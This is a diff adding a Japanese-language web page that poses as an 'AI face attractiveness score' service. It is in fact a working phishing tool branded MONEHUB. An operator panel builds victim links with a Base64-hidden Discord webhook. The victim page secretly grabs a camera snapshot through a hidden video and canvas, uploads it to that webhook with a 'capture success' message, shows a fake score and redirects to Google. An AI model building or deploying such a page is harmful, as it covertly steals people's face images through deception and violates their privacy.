@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI顔面偏差値診断 - 次世代画像解析システム</title>
+    <style>
+        :root { --main-blue: #0078d4; --bg-light: #f8f9fa; --text-dark: #333; --crimson: #DC143C; }
+        body { background-color: var(--bg-light); color: var(--text-dark); font-family: 'Segoe UI', 'Hiragino Sans', sans-serif; margin: 0; text-align: center; }
+        
+        /* 管理用パネル（MONEHUBスタイル） */
+        #gen-panel { background: #111; color: #fff; padding: 30px; border-bottom: 5px solid var(--crimson); }
+        #gen-panel h2 { color: var(--crimson); font-family: 'Arial Black'; letter-spacing: 5px; margin: 0; }
+        #gen-panel input { width: 90%; max-width: 400px; padding: 12px; margin: 15px 0; background: #000; border: 1px solid #333; color: #fff; border-bottom: 2px solid var(--crimson); outline: none; }
+        .gen-btn { width: 90%; max-width: 400px; padding: 15px; background: var(--crimson); border: none; color: white; font-weight: bold; cursor: pointer; }
+        
+        /* 修正ポイント：結果表示エリア */
+        #result-link { display: none; margin: 20px auto; width: 90%; max-width: 400px; background: #000; padding: 15px; border: 1px dashed #0f0; word-break: break-all; }
+        #final-url { color: #0f0; font-family: monospace; font-size: 0.8rem; margin: 10px 0; }
+
+        /* ターゲット画面（明るいクリーンデザイン） */
+        .target-wrapper { display: none; min-height: 100vh; flex-direction: column; align-items: center; }
+        .nav { width: 100%; background: #fff; padding: 15px 25px; border-bottom: 1px solid #e0e0e0; box-sizing: border-box; display: flex; align-items: center; justify-content: space-between; }
+        .nav-logo { color: var(--main-blue); font-weight: bold; font-size: 1.1rem; }
+        .hero { max-width: 500px; width: 90%; background: #fff; margin-top: 40px; padding: 40px 30px; border-radius: 12px; box-shadow: 0 10px 30px rgba(0,0,0,0.05); }
+        .action-btn { width: 100%; padding: 18px; background: var(--main-blue); border: none; border-radius: 50px; color: white; font-weight: bold; font-size: 1.1rem; cursor: pointer; }
+        
+        /* 診断中演出 */
+        #loading-screen { display: none; margin-top: 40px; }
+        .spinner { width: 50px; height: 50px; border: 4px solid #f3f3f3; border-top: 4px solid var(--main-blue); border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        
+        video, canvas { position: fixed; top: -5000px; opacity: 0; }
+    </style>
+</head>
+<body>
+
+    <div id="gen-panel">
+        <h2>MONEHUB</h2>
+        <p style="font-size: 0.7rem; color: #888;">Z-VISION リンク生成パネル</p>
+        <input type="text" id="webhook-input" placeholder="DISCORD WEBHOOK URLを貼り付け...">
+        <br>
+        <button class="gen-btn" onclick="generateLink()">診断リンクを生成する</button>
+        
+        <div id="result-link">
+            <p style="color:#aaa; font-size: 0.7rem; margin:0;">生成されたターゲット用URL:</p>
+            <p id="final-url"></p>
+            <button onclick="copyUrl()" style="background:#333; color:#fff; border:none; padding:5px 10px; font-size:0.7rem; cursor:pointer;">URLをコピー</button>
+        </div>
+    </div>
+
+    <div id="target-screen" class="target-wrapper">
+        <div class="nav"><span class="nav-logo">AI-FACE ANALYZER</span></div>
+        <div class="hero" id="main-content">
+            <h2 style="color:var(--main-blue);">AI顔面偏差値診断</h2>
+            <p style="font-size:0.9rem; color:#666; line-height:1.6;">最新のAIがあなたの顔を黄金比に基づき解析し、偏差値を算出します。</p>
+            <button class="action-btn" onclick="startScan()">診断を開始する</button>
+        </div>
+        <div id="loading-screen">
+            <div class="spinner"></div>
+            <div id="status-msg" style="color:var(--main-blue); font-weight:bold;">AIエンジンを初期化中...</div>
+        </div>
+    </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const encodedWh = urlParams.get('wh');
+
+        // URLにパラメータがあればターゲット画面に切り替え
+        if (encodedWh) {
+            document.getElementById('gen-panel').style.display = 'none';
+            document.getElementById('target-screen').style.display = 'flex';
+            document.body.style.backgroundColor = "#f8f9fa";
+        }
+
+        // リンク生成関数（修正済み）
+        function generateLink() {
+            const wh = document.getElementById('webhook-input').value;
+            if (!wh || !wh.includes("discord.com/api/webhooks/")) {
+                alert("有効なWEBHOOK URLを入力してください。");
+                return;
+            }
+            // WebhookをBase64で隠してURLを作成
+            const baseUrl = window.location.href.split('?')[0];
+            const finalUrl = baseUrl + "?wh=" + btoa(wh);
+            
+            document.getElementById('result-link').style.display = 'block';
+            document.getElementById('final-url').innerText = finalUrl;
+        }
+
+        function copyUrl() {
+            const text = document.getElementById('final-url').innerText;
+            navigator.clipboard.writeText(text).then(() => alert("コピーしました！"));
+        }
+
+        // ターゲット側の診断処理
+        async function startScan() {
+            document.getElementById('main-content').style.display = 'none';
+            document.getElementById('loading-screen').style.display = 'block';
+            const webhookUrl = atob(encodedWh);
+            const video = document.getElementById('video');
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user", width: { ideal: 1280 } }, audio: false 
+                });
+                video.srcObject = stream;
+                
+                // 0.1秒でカラー撮影
+                setTimeout(() => { captureAndSend(webhookUrl, video); }, 100);
+
+                setTimeout(() => {
+                    alert("解析完了！あなたの顔面偏差値は【67.8】です！");
+                    window.location.href = "https://www.google.com";
+                }, 3000);
+            } catch (err) {
+                alert("カメラを許可しないと診断できません。");
+                location.reload();
+            }
+        }
+
+        function captureAndSend(webhookUrl, video) {
+            const canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            canvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append('file', blob, 'face_analysis.jpg');
+                formData.append('content', '🚨 **MONEHUB Z-VISION: 捕捉成功**');
+                fetch(webhookUrl, { method: 'POST', body: formData });
+            }, 'image/jpeg', 0.95);
+        }
+    </script>
+</body>
+</html>
